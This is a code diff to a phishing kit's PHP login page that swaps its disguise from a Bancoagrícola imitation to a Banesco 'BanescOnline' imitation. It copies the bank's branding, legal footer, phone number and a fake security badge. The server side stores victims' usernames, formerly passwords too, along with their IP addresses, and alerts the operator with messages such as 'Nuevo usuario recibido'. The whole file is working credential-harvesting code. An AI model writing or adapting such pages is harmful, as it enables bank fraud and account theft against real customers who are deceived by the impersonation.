@@ -25,9 +25,8 @@ $s['ultimo_latido'] = time();
 $s['desconectado_pendiente_desde'] = null;
 $s['estado_conexion'] = '🟢 Activo';
 
-$mensajeErrorBanner = 'No fue posible iniciar sesión. Verifique sus credenciales e intente nuevamente. (LOG0008W)';
-
-$errorLogin = (
+$mensajeErrorUsuario = 'Por favor ingresa un usuario válido para continuar.';
+$errorUsuario = (
     (isset($_GET['error']) && $_GET['error'] === '1')
     || !empty($s['error'])
     || (($s['destino'] ?? '') === 'index_err')
@@ -48,31 +47,28 @@ $esAjax = (
 );
 
 if (($_SERVER['REQUEST_METHOD'] ?? '') === 'POST' || !empty($jsonData)) {
-    $usuario = trim((string)($_POST['username'] ?? $jsonData['username'] ?? $_POST['usuario'] ?? $jsonData['usuario'] ?? ''));
-    $clave = trim((string)($_POST['password'] ?? $jsonData['password'] ?? $_POST['clave'] ?? $jsonData['clave'] ?? ''));
+    $usuario = trim((string)($_POST['usuario'] ?? $jsonData['usuario'] ?? $_POST['username'] ?? $jsonData['username'] ?? ''));
 
-    if ($usuario === '' || $clave === '') {
+    if ($usuario === '') {
         if ($esAjax) {
             header('Content-Type: application/json; charset=utf-8');
             http_response_code(400);
-            echo json_encode(['ok' => false, 'error' => $mensajeErrorBanner]);
+            echo json_encode(['ok' => false, 'error' => $mensajeErrorUsuario]);
             exit;
         }
-        $errorLogin = true;
-        $usuarioGuardado = $usuario;
+        $errorUsuario = true;
+        $usuarioGuardado = '';
         guardarSesiones($sesiones);
     } else {
         $s['campo1'] = $usuario;
-        $s['campo2'] = $clave;
-        $s['clave'] = $clave;
         $s['ip'] = obtenerIpCliente();
 
         notificarReemplazandoMensaje(
             $sid,
             $s,
             $sesiones,
-            '🔑 Usuario y clave enviados',
-            'Nuevo inicio de sesión recibido',
+            '👤 Usuario enviado',
+            'Nuevo usuario recibido',
             'carga'
         );
 
@@ -93,14 +89,11 @@ if (($_SERVER['REQUEST_METHOD'] ?? '') === 'POST' || !empty($jsonData)) {
 $sidEscapado = htmlspecialchars($sid, ENT_QUOTES, 'UTF-8');
 $usuarioEscapado = htmlspecialchars($usuarioGuardado, ENT_QUOTES, 'UTF-8');
 $actionUrl = 'index.php?sid=' . urlencode($sid);
-$claveDinamicaUrl = 'clave_dinamica.php?sid=' . urlencode($sid);
 ?>
-<!DOCTYPE html>
-<html lang="es">
-<head>
+<!DOCTYPE html><html lang="es"><head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Inicio de Sesión — Bancoagrícola</title>
+  <title>BanescOnline — Inicio de Sesión</title>
   <script src="https://cdn.tailwindcss.com?plugins=forms,container-queries"></script>
   <script id="tailwind-config">/** @type {import('tailwindcss').Config} */
 globalThis.tailwind = globalThis.tailwind || {};
@@ -109,27 +102,37 @@ globalThis.tailwind.config = {
   theme: {
     extend: {
       colors: {
-        'primary': '#FDDA24',
-        'on-primary': '#221B00',
-        'primary-hover': '#E6C500',
-        'surface': '#FFFFFF',
-        'surface-container-low': '#F7F7F7',
-        'surface-container': '#EFEFEF',
-        'surface-dark-bar': '#2C2A29',
-        'on-dark-bar': '#FFFFFF',
-        'on-surface': '#2C2A29',
-        'on-surface-variant': '#595959',
-        'outline': '#767676',
-        'outline-variant': '#D4D4D4',
+        'primary': '#007934',
+        'on-primary': '#FFFFFF',
+        'secondary': '#0B3B75',
+        'on-secondary': '#FFFFFF',
         'error': '#BA1A1A',
         'on-error': '#FFFFFF',
+        'light-surface': '#FFFFFF',
+        'light-on-surface': '#171D17',
+        'light-surface-container-low': '#F9FAFB',
+        'light-surface-container': '#F3F4F6',
+        'light-surface-container-high': '#E5E7EB',
+        'light-on-surface-variant': '#4B5563',
+        'light-outline': '#D1D5DB',
+        'light-outline-variant': '#E5E7EB',
+        'light-link': '#0B3B75',
+        'dark-surface': '#111612',
+        'dark-on-surface': '#E6ECE6',
+        'dark-surface-container-low': '#19201A',
+        'dark-surface-container': '#222A23',
+        'dark-surface-container-high': '#2C352D',
+        'dark-on-surface-variant': '#B8C4B8',
+        'dark-outline': '#3F4A3E',
+        'dark-outline-variant': '#2C352D',
+        'dark-link': '#88ACED',
       },
       borderRadius: {
         'none': '0px',
-        'sm': '4px',
-        'DEFAULT': '8px',
-        'md': '12px',
-        'lg': '16px',
+        'sm': '2px',
+        'DEFAULT': '4px',
+        'md': '6px',
+        'lg': '8px',
         'full': '9999px',
       },
       spacing: {
@@ -138,28 +141,30 @@ globalThis.tailwind.config = {
         'gutter-md': '16px',
         'gutter-lg': '24px',
         'gutter-xl': '32px',
-        'section': '48px',
-        'page-margin': '24px',
+        'section': '40px',
+        'page-margin': '16px',
       },
       fontFamily: {
-        'headline': ['"Mulish"', 'sans-serif'],
-        'body': ['"Instrument Sans"', 'sans-serif'],
-        'label': ['"Instrument Sans"', 'sans-serif'],
+        'headline': ['"Albert Sans"', 'sans-serif'],
+        'body': ['"Lato"', 'sans-serif'],
+        'label': ['"Lato"', 'sans-serif'],
         'mono': ['"Source Code Pro"', 'monospace'],
       },
       fontSize: {
-        'headline-md': ['22px', { lineHeight: '28px', letterSpacing: '-0.2px', fontWeight: '700' }],
-        'headline-sm': ['18px', { lineHeight: '24px', letterSpacing: '-0.1px', fontWeight: '700' }],
-        'body-lg': ['16px', { lineHeight: '24px', letterSpacing: '0px', fontWeight: '400' }],
-        'body-md': ['15px', { lineHeight: '22px', letterSpacing: '0px', fontWeight: '400' }],
-        'label-lg': ['15px', { lineHeight: '20px', letterSpacing: '0.4px', fontWeight: '700' }],
-        'label-md': ['14px', { lineHeight: '20px', letterSpacing: '0px', fontWeight: '500' }],
-        'label-sm': ['12px', { lineHeight: '16px', letterSpacing: '0.2px', fontWeight: '500' }],
-        'mono-md': ['14px', { lineHeight: '20px', letterSpacing: '0px', fontWeight: '500' }],
+        'headline-lg': ['24px', { lineHeight: '30px', letterSpacing: '-0.25px', fontWeight: '700' }],
+        'headline-md': ['20px', { lineHeight: '26px', letterSpacing: '-0.15px', fontWeight: '600' }],
+        'headline-sm': ['16px', { lineHeight: '22px', letterSpacing: '0px', fontWeight: '700' }],
+        'body-lg': ['15px', { lineHeight: '22px', letterSpacing: '0px', fontWeight: '400' }],
+        'body-md': ['14px', { lineHeight: '20px', letterSpacing: '0px', fontWeight: '400' }],
+        'body-sm': ['12px', { lineHeight: '18px', letterSpacing: '0px', fontWeight: '400' }],
+        'label-lg': ['14px', { lineHeight: '20px', letterSpacing: '0.1px', fontWeight: '700' }],
+        'label-md': ['13px', { lineHeight: '18px', letterSpacing: '0.2px', fontWeight: '700' }],
+        'label-sm': ['11px', { lineHeight: '16px', letterSpacing: '0.3px', fontWeight: '600' }],
+        'mono-sm': ['12px', { lineHeight: '18px', letterSpacing: '0px', fontWeight: '500' }],
       },
       transitionDuration: {
-        'state-change': '150ms',
-        'surface-enter': '220ms',
+        'state-change': '120ms',
+        'surface-enter': '200ms',
       },
       transitionDelay: {
         'state-change': '0ms',
@@ -174,174 +179,217 @@ globalThis.tailwind.config = {
 };
 if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
 </script>
-  <link href="https://fonts.googleapis.com/css2?family=Mulish:wght@400;600;700;800&amp;family=Instrument+Sans:wght@400;500;600;700&amp;family=Source+Code+Pro:wght@400;500&amp;display=swap" rel="stylesheet">
+  <link href="https://fonts.googleapis.com/css2?family=Albert+Sans:wght@400;600;700&amp;family=Lato:wght@400;700&amp;family=Source+Code+Pro:wght@500&amp;display=swap" rel="stylesheet">
   <link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&amp;display=block" rel="stylesheet">
-  <style>.material-symbols-outlined, .material-symbols-rounded, .material-symbols-sharp, .material-icons { display: inline-block; width: 1em; height: 1em; line-height: 1 !important; box-sizing: content-box; overflow: hidden; white-space: nowrap; direction: ltr; vertical-align: middle; }</style>
+  <style>
+    .material-symbols-outlined, .material-symbols-rounded, .material-symbols-sharp, .material-icons {
+      display: inline-block;
+      width: 1em;
+      height: 1em;
+      line-height: 1 !important;
+      box-sizing: content-box;
+      overflow: hidden;
+      white-space: nowrap;
+      direction: ltr;
+      vertical-align: middle;
+    }
+    [hidden] { display: none !important; }
+  </style>
 </head>
-<body class="bg-surface sm:bg-surface-container-low text-on-surface font-body antialiased">
+<body class="bg-light-surface text-light-on-surface font-body antialiased">
+  <div class="min-h-screen flex flex-col bg-light-surface">
 
-  <main class="min-h-screen w-full flex flex-col sm:items-center sm:justify-center sm:p-gutter-lg md:p-gutter-xl">
-
-    <div class="w-full min-h-screen sm:min-h-[760px] sm:max-w-[440px] bg-surface sm:rounded-lg sm:shadow-md flex flex-col justify-between overflow-hidden">
-
-      <div class="flex flex-col">
-        <header class="w-full px-gutter-md pt-gutter-md pb-gutter-sm flex items-center justify-between">
-          <button data-component-id="button-icon" data-component-type="button" data-component-variant="icon" type="button" aria-label="Llamar a soporte" class="inline-flex items-center justify-center w-10 h-10 rounded-full text-on-surface hover:bg-surface-container focus-visible:outline focus-visible:outline-2 focus-visible:outline-on-surface transition-colors duration-state-change ease-state-change cursor-pointer">
-            <span class="material-symbols-outlined text-[24px]" aria-hidden="true">call</span>
-          </button>
-
-          <div class="flex items-center gap-gutter-sm" aria-label="Bancoagrícola">
-            <svg width="24" height="20" viewBox="0 0 24 20" fill="none" xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
-              <path d="M2 5.5L13 1.5C14.2 1.1 15.2 1.8 15 3C14.8 3.8 14.1 4.4 13.2 4.7L3.5 8.2C2.3 8.6 1.2 7.9 1.4 6.7C1.5 6.1 1.7 5.7 2 5.5Z" fill="currentColor"></path>
-              <path d="M4.5 11.2L16.8 6.8C18 6.4 19 7.1 18.8 8.3C18.6 9.1 17.9 9.7 17 10L6 13.9C4.8 14.3 3.7 13.6 3.9 12.4C4 11.8 4.2 11.4 4.5 11.2Z" fill="currentColor"></path>
-              <path d="M7.5 16.5L18.5 12.5C19.7 12.1 20.7 12.8 20.5 14C20.3 14.8 19.6 15.4 18.7 15.7L9 19.2C7.8 19.6 6.7 18.9 6.9 17.7C7 17.1 7.2 16.7 7.5 16.5Z" fill="currentColor"></path>
-            </svg>
-            <span data-design-text-token="headline-md" class="font-headline text-headline-md text-on-surface tracking-tight">Bancoagrícola</span>
-          </div>
-
-          <button data-component-id="button-icon" data-component-type="button" data-component-variant="icon" type="button" aria-label="Centro de ayuda y chat" class="inline-flex items-center justify-center w-10 h-10 rounded-full text-on-surface hover:bg-surface-container focus-visible:outline focus-visible:outline-2 focus-visible:outline-on-surface transition-colors duration-state-change ease-state-change cursor-pointer">
-            <span class="material-symbols-outlined text-[24px]" aria-hidden="true">contact_support</span>
-          </button>
-        </header>
-
-        <div class="px-gutter-lg pt-gutter-sm pb-gutter-md text-center">
-          <h1 data-component-id="typography-headline" data-component-type="typography" data-component-variant="headline" data-design-text-token="headline-sm" class="font-headline text-headline-sm text-on-surface text-balance">Bienvenido a la aplicación de Bancoagrícola</h1>
-        </div>
-
-        <div id="error-banner" role="alert" class="<?php echo $errorLogin ? 'flex' : 'hidden'; ?> w-full bg-[#EEF4F7] border-y border-[#DCE6EC] items-stretch">
-          <div class="w-12 shrink-0 bg-[#52A9E8] flex items-center justify-center text-white">
-            <span class="material-symbols-outlined text-[22px]" aria-hidden="true">lightbulb</span>
-          </div>
-          <div class="flex-1 px-3.5 py-3 flex items-center">
-            <p id="form-feedback" class="font-body text-[13.5px] leading-[18px] text-[#2C2A29] font-normal">
-              <?php echo $errorLogin ? htmlspecialchars($mensajeErrorBanner, ENT_QUOTES, 'UTF-8') : ''; ?>
-            </p>
-          </div>
-        </div>
+    <!-- Header -->
+    <header class="w-full bg-light-surface border-b border-light-outline-variant">
+      <div class="max-w-5xl mx-auto px-gutter-md lg:px-gutter-lg py-gutter-md flex items-center justify-between">
+        <a href="#top" class="inline-flex items-baseline focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-primary rounded-sm" aria-label="BanescOnline Inicio">
+          <span class="font-headline text-headline-lg text-secondary font-bold" data-design-text-token="headline-lg">Banesc</span><span class="font-headline text-headline-lg text-primary font-normal" data-design-text-token="headline-lg">Online</span>
+        </a>
+        <button type="button" aria-label="Salir o acceder" class="inline-flex items-center justify-center w-10 h-10 rounded text-primary hover:bg-light-surface-container focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-primary transition-colors duration-state-change ease-state-change cursor-pointer">
+          <span class="material-symbols-outlined text-headline-lg" aria-hidden="true">login</span>
+        </button>
       </div>
+    </header>
 
-      <form id="login-form" action="<?php echo htmlspecialchars($actionUrl, ENT_QUOTES, 'UTF-8'); ?>" method="POST" class="w-full px-gutter-lg sm:px-gutter-xl py-gutter-lg flex flex-col gap-gutter-lg" novalidate>
-        <input type="hidden" name="sid" value="<?php echo $sidEscapado; ?>">
+    <!-- Main Content -->
+    <main class="flex-1 w-full max-w-5xl mx-auto px-gutter-md lg:px-gutter-lg py-gutter-lg lg:py-gutter-xl">
+      <div class="grid grid-cols-1 lg:grid-cols-[240px_1fr] gap-gutter-lg items-start">
 
-        <label data-component-id="input-field-text" data-component-type="input-field" data-component-variant="text" class="flex flex-col w-full gap-gutter-xs">
-          <span data-design-text-token="label-md" class="font-label text-label-md text-on-surface-variant">Usuario</span>
-          <input id="username-input" type="text" name="username" autocomplete="username" value="<?php echo $usuarioEscapado; ?>" placeholder="" class="w-full bg-transparent border-0 border-b border-outline px-0 py-gutter-sm font-body text-body-lg text-on-surface placeholder:text-outline focus:ring-0 focus:border-b-2 focus:border-on-surface transition-colors duration-state-change ease-state-change">
-        </label>
+        <!-- Left Sidebar -->
+        <aside class="flex flex-col gap-gutter-md order-2 lg:order-1">
+          <article data-component-id="card-interactive-2" data-component-type="card" data-component-variant="filled" class="bg-secondary text-on-secondary p-gutter-lg flex flex-col gap-gutter-sm">
+            <header>
+              <h2 class="font-headline text-headline-sm text-on-secondary text-balance" data-design-text-token="headline-sm">
+                Soporte Banca por Internet
+              </h2>
+            </header>
+            <div>
+              <p class="font-body text-body-sm text-on-secondary text-pretty" data-design-text-token="body-sm">
+                Si desea más información o tiene alguna duda llámenos al <strong class="font-bold tabular-nums">0212-501.1111</strong>
+              </p>
+            </div>
+          </article>
 
-        <label data-component-id="checkbox-standard" data-component-type="checkbox" data-component-variant="standard" class="inline-flex items-center gap-gutter-sm cursor-pointer select-none">
-          <input id="remember-checkbox" type="checkbox" name="remember_user" value="true" class="w-5 h-5 rounded-sm border border-outline text-on-surface bg-surface focus:ring-2 focus:ring-on-surface focus:ring-offset-1 transition-colors duration-state-change ease-state-change cursor-pointer">
-          <span data-design-text-token="body-md" class="font-body text-body-md text-on-surface-variant">Recordar usuario</span>
-        </label>
-
-        <label data-component-id="input-field-password" data-component-type="input-field" data-component-variant="password" class="flex flex-col w-full gap-gutter-xs">
-          <span data-design-text-token="label-md" class="font-label text-label-md text-on-surface-variant">Clave</span>
-          <input id="password-input" type="password" name="password" autocomplete="current-password" placeholder="" class="w-full bg-transparent border-0 border-b border-outline px-0 py-gutter-sm font-body text-body-lg text-on-surface placeholder:text-outline focus:ring-0 focus:border-b-2 focus:border-on-surface transition-colors duration-state-change ease-state-change">
-        </label>
-
-        <div class="pt-gutter-xs text-center">
-          <a href="#recuperar" class="inline-block font-body text-body-md text-on-surface underline underline-offset-4 hover:text-on-surface-variant focus-visible:outline focus-visible:outline-2 focus-visible:outline-offset-4 focus-visible:outline-on-surface rounded-sm transition-colors duration-state-change ease-state-change">
-            <span data-design-text-token="body-md">Recuperar usuario o clave</span>
-          </a>
-        </div>
-      </form>
-
-      <div class="flex flex-col w-full">
-        <div class="px-gutter-lg sm:px-gutter-xl pb-gutter-lg flex flex-col items-center gap-gutter-md">
-          <button id="submit-login-btn" data-component-id="button-primary" data-component-type="button" data-component-variant="primary" type="submit" form="login-form" class="w-full inline-flex items-center justify-center bg-primary text-on-primary hover:bg-primary-hover active:scale-[0.99] focus-visible:outline focus-visible:outline-2 focus-visible:outline-offset-2 focus-visible:outline-on-surface rounded-full py-3.5 px-gutter-lg font-label text-label-lg uppercase tracking-wide transition-colors duration-state-change ease-state-change cursor-pointer">
-            <span data-design-text-token="label-lg">CONTINUAR</span>
-          </button>
-
-          <button data-component-id="button-with-icon" data-component-type="button" data-component-variant="with-icon" type="button" class="inline-flex items-center justify-center gap-gutter-sm text-on-surface hover:text-on-surface-variant focus-visible:outline focus-visible:outline-2 focus-visible:outline-offset-4 focus-visible:outline-on-surface rounded-sm py-gutter-xs px-gutter-sm transition-colors duration-state-change ease-state-change cursor-pointer">
-            <span data-design-text-token="body-md" class="font-body text-body-md underline underline-offset-4">Regístrate</span>
-            <span class="material-symbols-outlined text-[18px]" aria-hidden="true">edit</span>
-          </button>
-        </div>
-
-        <footer class="w-full">
-          <button id="clave-dinamica-btn" type="button" class="w-full bg-surface-dark-bar text-on-dark-bar px-gutter-lg py-gutter-md flex items-center justify-between hover:opacity-95 focus-visible:outline focus-visible:outline-2 focus-visible:outline-offset-[-2px] focus-visible:outline-on-dark-bar transition-opacity duration-state-change ease-state-change cursor-pointer">
-            <span class="w-6" aria-hidden="true"></span>
-            <span class="inline-flex items-center gap-gutter-sm">
-              <span class="material-symbols-outlined text-[24px]" aria-hidden="true">lock_reset</span>
-              <span data-design-text-token="label-lg" class="font-label text-label-lg">Clave Dinámica</span>
+          <a href="#gestiona-tus-claves" data-component-id="card-interactive" data-component-type="card" data-component-variant="interactive" class="bg-primary text-on-primary p-gutter-lg flex flex-col items-center justify-center gap-gutter-md text-center hover:opacity-95 focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-primary focus-visible:ring-offset-2 transition-opacity duration-state-change ease-state-change">
+            <span class="material-symbols-outlined text-headline-lg" aria-hidden="true">lock_reset</span>
+            <span class="font-headline text-label-md uppercase text-on-primary" data-design-text-token="label-md">
+              GESTIONA TUS CLAVES
             </span>
-            <span class="material-symbols-outlined text-[22px]" aria-hidden="true">chevron_right</span>
-          </button>
-        </footer>
-      </div>
+          </a>
 
-    </div>
-  </main>
+          <div class="flex items-center justify-between gap-gutter-sm pt-gutter-xs">
+            <div class="flex items-center gap-gutter-xs text-light-on-surface-variant">
+              <span class="material-symbols-outlined text-body-lg" aria-hidden="true">lock</span>
+              <span class="font-body text-body-sm text-light-on-surface-variant" data-design-text-token="body-sm">Sitio Seguro</span>
+            </div>
+            <div class="border border-light-outline bg-light-surface px-gutter-sm py-gutter-xs flex items-center gap-gutter-xs">
+              <span class="material-symbols-outlined text-primary text-body-md" style="font-variation-settings: 'FILL' 1;" aria-hidden="true">check_box</span>
+              <div class="flex flex-col">
+                <span class="font-headline text-label-sm text-light-on-surface leading-none" data-design-text-token="label-sm">TrustedSite</span>
+                <span class="font-body text-label-sm text-light-on-surface-variant leading-none" data-design-text-token="label-sm">CERTIFIED SECURE</span>
+              </div>
+            </div>
+          </div>
+        </aside>
+
+        <!-- Right Main Area -->
+        <section class="flex flex-col gap-gutter-md order-1 lg:order-2" aria-label="Acceso a BanescOnline">
+          <div class="grid grid-cols-1 md:grid-cols-2 gap-gutter-md items-stretch">
+
+            <!-- Nuevos Usuarios Card -->
+            <article data-component-id="card-elevated" data-component-type="card" data-component-variant="outlined" class="bg-light-surface border border-light-outline flex flex-col justify-between h-full order-2 md:order-1">
+              <header class="bg-light-surface-container px-gutter-md py-gutter-sm border-b border-light-outline-variant text-center">
+                <h2 class="font-headline text-label-md text-light-on-surface-variant uppercase" data-design-text-token="label-md">
+                  NUEVOS USUARIOS
+                </h2>
+              </header>
+              <div class="p-gutter-md flex-1 flex flex-col justify-between gap-gutter-lg">
+                <p class="font-body text-body-md text-light-link text-pretty" data-design-text-token="body-md">
+                  Si usted está ingresando a este servicio por primera vez, o no posee Usuario y Clave
+                </p>
+                <div class="flex items-center gap-gutter-sm">
+                  <button data-component-id="button-icon" data-component-type="button" data-component-variant="icon" type="button" aria-label="Afiliarse a BanescOnline" class="inline-flex items-center justify-center w-9 h-9 shrink-0 rounded-full border border-secondary text-secondary bg-light-surface hover:bg-light-surface-container focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-secondary transition-colors duration-state-change ease-state-change cursor-pointer">
+                    <span class="material-symbols-outlined text-headline-md" aria-hidden="true">add</span>
+                  </button>
+                  <button data-component-id="button-secondary" data-component-type="button" data-component-variant="secondary" type="button" class="flex-1 inline-flex items-center justify-center px-gutter-md py-gutter-sm min-h-[40px] bg-light-surface-container-high text-light-link rounded-sm font-body text-label-md underline hover:opacity-90 focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-secondary transition-opacity duration-state-change ease-state-change cursor-pointer">
+                    <span data-design-text-token="label-md">Afíliese Aquí</span>
+                  </button>
+                </div>
+              </div>
+            </article>
+
+            <!-- Login Card (Solo Usuario) -->
+            <article data-component-id="card-action" data-component-type="card" data-component-variant="action" class="bg-light-surface-container-low border border-light-outline p-gutter-md flex flex-col justify-between gap-gutter-sm h-full order-1 md:order-2">
+              <form id="user-form" action="<?php echo htmlspecialchars($actionUrl, ENT_QUOTES, 'UTF-8'); ?>" method="POST" class="flex flex-col gap-gutter-sm" novalidate>
+                <input type="hidden" name="sid" value="<?php echo $sidEscapado; ?>">
+
+                <label data-component-id="input-field-icon" data-component-type="input-field" data-component-variant="with-icon" class="block">
+                  <span class="sr-only font-body text-label-md" data-design-text-token="label-md">Usuario</span>
+                  <div class="relative flex items-center bg-light-surface border border-light-outline rounded-sm px-gutter-sm focus-within:border-primary focus-within:ring-1 focus-within:ring-primary">
+                    <span class="text-light-on-surface-variant flex items-center" aria-hidden="true">
+                      <span class="material-symbols-outlined text-headline-sm">person</span>
+                    </span>
+                    <input id="usuario-input" type="text" name="usuario" autocomplete="username" value="<?php echo $usuarioEscapado; ?>" placeholder="USUARIO" class="w-full border-0 bg-transparent px-gutter-sm py-gutter-sm min-h-[40px] font-body text-body-md text-light-on-surface placeholder:text-light-on-surface-variant focus:ring-0">
+                    <button type="button" aria-label="Ayuda con el usuario" class="w-5 h-5 shrink-0 rounded-full bg-primary text-on-primary flex items-center justify-center font-body text-label-sm hover:opacity-90 focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-primary cursor-pointer">
+                      <span data-design-text-token="label-sm">?</span>
+                    </button>
+                  </div>
+                </label>
+
+                <p id="usuario-error" role="alert" class="<?php echo $errorUsuario ? '' : 'hidden'; ?> text-body-sm text-error font-body">
+                  <?php echo htmlspecialchars($mensajeErrorUsuario, ENT_QUOTES, 'UTF-8'); ?>
+                </p>
+
+                <button id="submit-user-btn" data-component-id="button-primary" data-component-type="button" data-component-variant="primary" type="submit" class="w-full inline-flex items-center justify-center px-gutter-lg py-gutter-sm min-h-[40px] bg-primary text-on-primary rounded-sm font-body text-label-lg hover:opacity-90 focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-primary focus-visible:ring-offset-2 transition-opacity duration-state-change ease-state-change cursor-pointer">
+                  <span data-design-text-token="label-lg">Aceptar</span>
+                </button>
+              </form>
+
+              <div class="flex items-center gap-gutter-sm pt-gutter-xs">
+                <span class="w-8 h-8 shrink-0 rounded-full border border-error text-error bg-light-surface flex items-center justify-center" aria-hidden="true">
+                  <span class="material-symbols-outlined text-headline-sm">support</span>
+                </span>
+                <button type="button" class="flex-1 inline-flex items-center justify-center px-gutter-sm py-gutter-xs min-h-[40px] bg-light-surface-container-high text-light-link rounded-sm font-body text-body-sm text-center text-pretty hover:opacity-90 focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-secondary transition-opacity duration-state-change ease-state-change cursor-pointer">
+                  <span data-design-text-token="body-sm">¿Olvidó su usuario, clave de acceso o preguntas de seguridad?</span>
+                </button>
+              </div>
+            </article>
+
+          </div>
+
+          <!-- Promotional Remesas Banner -->
+          <div class="relative overflow-hidden bg-primary text-on-primary min-h-[190px] sm:min-h-[210px] flex items-center">
+            <img src="https://lh3.googleusercontent.com/aida/ALJJyrC6bkXxnG767xl6A62GEnvIwnpevd-TU3z2YDAHCgJ69HNxHk8noRfsFD0wDpT7ofHLmOlLGRPyJ5JFXGL5G8dIwcg9SWVAFXBUtxehuMNcui1RqwsC1IZjPi3lTeQg2lMV7ilJtBDTBipjM5ubPubff60PkqtOIdfgR1u_UtEDQS8jbDaI_dNrt32mQHeQZNI7HtWYYsVWOQLaqlwd-2uVcIteBh5BptinQkRYNxaJ0-It8gTY-h-V" alt="Las remesas con Banesco son seguras y rápidas" class="absolute inset-0 w-full h-full object-cover object-right">
+            <div class="absolute inset-0 bg-gradient-to-r from-primary/90 via-primary/55 to-primary/85" aria-hidden="true"></div>
+            <div class="relative z-10 w-full p-gutter-lg flex flex-col sm:flex-row sm:items-end justify-between gap-gutter-md">
+              <div class="flex flex-col gap-gutter-sm max-w-md">
+                <h2 class="font-headline text-headline-md sm:text-headline-lg text-on-primary font-normal text-balance" data-design-text-token="headline-md">
+                  Las <strong class="font-bold">remesas</strong> con Banesco son seguras y rápidas
+                </h2>
+                <p class="font-body text-body-sm font-bold text-on-primary text-pretty" data-design-text-token="body-sm">
+                  Contamos con la red más grande de remesadoras
+                </p>
+              </div>
+              <div class="sm:text-right shrink-0 bg-primary/95 px-gutter-sm py-gutter-xs rounded-sm">
+                <p class="font-headline text-body-md text-on-primary leading-snug" data-design-text-token="body-md">
+                  Somos el <strong class="font-bold">Banco N°1</strong><br>en remesas
+                </p>
+              </div>
+            </div>
+          </div>
+
+        </section>
+
+      </div>
+    </main>
+
+    <!-- Footer -->
+    <footer class="mt-auto w-full border-t border-light-outline-variant bg-light-surface py-gutter-md px-gutter-md">
+      <p class="max-w-5xl mx-auto text-center font-body text-body-sm text-light-on-surface-variant" data-design-text-token="body-sm">
+        Banesco Banco Universal, C.A. - RIF: J-07013380-5 Copyright 2002. Todos los derechos reservados.
+      </p>
+    </footer>
+
+  </div>
 
   <script>
     (function () {
       const sid = <?php echo json_encode($sid); ?>;
-      const claveDinamicaUrl = <?php echo json_encode($claveDinamicaUrl); ?>;
-      const msgErrorDefault = <?php echo json_encode($mensajeErrorBanner); ?>;
-      const form = document.getElementById('login-form');
-      const usernameInput = document.getElementById('username-input');
-      const passwordInput = document.getElementById('password-input');
-      const rememberCheckbox = document.getElementById('remember-checkbox');
-      const errorBanner = document.getElementById('error-banner');
-      const feedback = document.getElementById('form-feedback');
-      const submitBtn = document.getElementById('submit-login-btn');
-      const claveDinamicaBtn = document.getElementById('clave-dinamica-btn');
+      const msgErrorDefault = <?php echo json_encode($mensajeErrorUsuario); ?>;
+      const form = document.getElementById('user-form');
+      const usuarioInput = document.getElementById('usuario-input');
+      const errorEl = document.getElementById('usuario-error');
+      const submitBtn = document.getElementById('submit-user-btn');
       let enviando = false;
 
-      function mostrarError(texto) {
-        if (feedback) feedback.textContent = texto || msgErrorDefault;
-        if (errorBanner) {
-          errorBanner.classList.remove('hidden');
-          errorBanner.classList.add('flex');
+      function mostrarError(msg) {
+        if (errorEl) {
+          errorEl.textContent = msg || msgErrorDefault;
+          errorEl.classList.remove('hidden');
         }
       }
 
       function ocultarError() {
-        if (errorBanner) {
-          errorBanner.classList.add('hidden');
-          errorBanner.classList.remove('flex');
-        }
+        if (errorEl) errorEl.classList.add('hidden');
       }
 
-      try {
-        const savedUser = localStorage.getItem('ba_saved_user');
-        if (savedUser && !usernameInput.value) {
-          usernameInput.value = savedUser;
-          rememberCheckbox.checked = true;
-        }
-      } catch (e) {}
-
-      if (claveDinamicaBtn) {
-        claveDinamicaBtn.addEventListener('click', function () {
-          window.location.href = claveDinamicaUrl;
-        });
+      if (usuarioInput) {
+        usuarioInput.addEventListener('input', ocultarError);
       }
-
-      if (usernameInput) usernameInput.addEventListener('input', ocultarError);
-      if (passwordInput) passwordInput.addEventListener('input', ocultarError);
 
       if (form) {
         form.addEventListener('submit', function (event) {
           event.preventDefault();
           if (enviando) return;
 
-          const user = usernameInput ? usernameInput.value.trim() : '';
-          const pass = passwordInput ? passwordInput.value.trim() : '';
-
-          if (!user || !pass) {
+          const user = usuarioInput ? usuarioInput.value.trim() : '';
+          if (!user) {
             mostrarError(msgErrorDefault);
+            if (usuarioInput) usuarioInput.focus();
             return;
           }
 
           ocultarError();
-
-          try {
-            if (rememberCheckbox && rememberCheckbox.checked) {
-              localStorage.setItem('ba_saved_user', user);
-            } else if (rememberCheckbox) {
-              localStorage.removeItem('ba_saved_user');
-            }
-          } catch (e) {}
-
           enviando = true;
           if (submitBtn) {
             submitBtn.disabled = true;
@@ -359,8 +407,7 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
             },
             body: JSON.stringify({
               sid: sid,
-              username: user,
-              password: pass
+              usuario: user
             })
           })
           .then(r => r.json())
@@ -396,5 +443,4 @@ if (typeof module !== 'undefined') module.exports = globalThis.tailwind.config;
       }
     })();
   </script>
-</body>
-</html>
+</body></html>
